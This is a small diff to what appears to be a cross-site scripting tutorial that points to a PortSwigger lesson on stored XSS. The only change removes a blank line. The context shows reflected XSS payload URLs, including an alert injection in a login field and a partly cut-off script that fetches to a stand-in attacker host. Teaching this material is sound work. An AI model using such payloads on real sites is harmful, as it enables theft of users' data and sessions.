@@ -26,7 +26,6 @@ https://vulnerable-website.com/contact?message=<script>fetch('https://attacker.c
 
 ````
 https://vulnerable-website.com/login?username=<script>alert('XSS');</script>&password=anything
-
 ````
 
 ### Level 2 covers **[Stored XSS](https://portswigger.net/web-security/cross-site-scripting/stored)**
